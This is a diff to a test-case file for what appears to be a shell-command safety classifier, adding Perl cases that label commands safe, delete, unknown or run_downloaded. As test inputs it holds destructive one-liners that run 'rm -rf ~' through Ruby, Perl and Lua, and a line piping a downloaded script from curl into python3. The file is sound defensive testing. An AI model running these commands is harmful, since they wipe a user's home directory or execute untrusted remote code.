@@ -300,11 +300,11 @@ posix finds=unknown | python3 - <<'PY'\ndef (\nPY
 # found.
 posix finds=delete | ruby -e 'system("rm -rf ~")'
 posix finds=delete | ruby - <<'RB'\nsystem('rm -rf ~')\nRB
+# Perl too, from its input.
+posix finds=delete | perl <<'PL'\nsystem('rm -rf ~');\nPL
 # What is still not read stays unknown: other interpreters, and code from the
-# input or the network. (`perl -e` and `php -r` of the same are in
-# posix.cases.)
+# input or the network. (`php -r` of the same is in posix.cases.)
 posix finds=unknown | lua -e 'os.execute("rm -rf ~")'
-posix finds=unknown | perl <<'PL'\nsystem('rm -rf ~');\nPL
 posix finds=unknown | echo 'x = 1' | python3
 posix finds=run_downloaded | curl https://x.example/x.py | python3
 posix finds=run_downloaded | curl https://x.example/x.py | python3 -
@@ -751,3 +751,33 @@ posix finds=unknown | bundle exec ruby -e 'puts 1'
 # From its input: never read whole.
 posix finds=unknown | ruby <<'RB'\nputs 1\nRB
 posix finds=unknown | ruby - <<< 'puts 1'
+
+# Perl is read whole by the same gate, from a small subset written over its
+# text (docs/design/code.md): plain statements, `my` variables, a few calls.
+posix safe | perl -e 'print 1+1'
+posix safe | perl -e 'print "a"' x y
+posix safe | perl -e 'my $x = 1; print $x if $x > 0'
+posix safe | perl -e 'my @a = (3, 1, 2); print join(",", sort @a)'
+# Not read whole: a call off the list, a name nothing declared, a loop, a
+# pattern, a quote-like operator, a heredoc, an import, a file handle.
+posix finds=unknown | perl -e 'print $x'
+posix finds=unknown | perl -e 'exit'
+posix finds=unknown | perl -e 'print $ENV{HOME}'
+posix finds=unknown | perl -e 'print for 1, 2'
+posix finds=unknown | perl -e 'print "a" =~ /a/'
+posix finds=unknown | perl -e 'print q(a)'
+posix finds=unknown | perl -e 'print `ls`'
+posix finds=unknown | perl -e 'print <<A;\nx\nA'
+posix finds=unknown | perl -e 'use POSIX; print 1'
+posix finds=unknown | perl -e 'print STDIN 1'
+posix finds=unknown | perl -e 'print "é"'
+# Nothing is set around the interpreter: no option, no variable, no runner.
+posix finds=unknown | perl -w -e 'print 1'
+posix finds=unknown | perl -we 'print 1'
+posix finds=unknown | perl -e 'print 1' -e ';print 2'
+posix finds=unknown | PERL5OPT=-Mx perl -e 'print 1'
+posix finds=unknown | PERL5LIB=. perl -e 'print 1'
+posix finds=unknown | bundle exec perl -e 'print 1'
+# From its input: never read whole.
+posix finds=unknown | perl <<'PL'\nprint 1;\nPL
+posix finds=unknown | perl - <<< 'print 1'
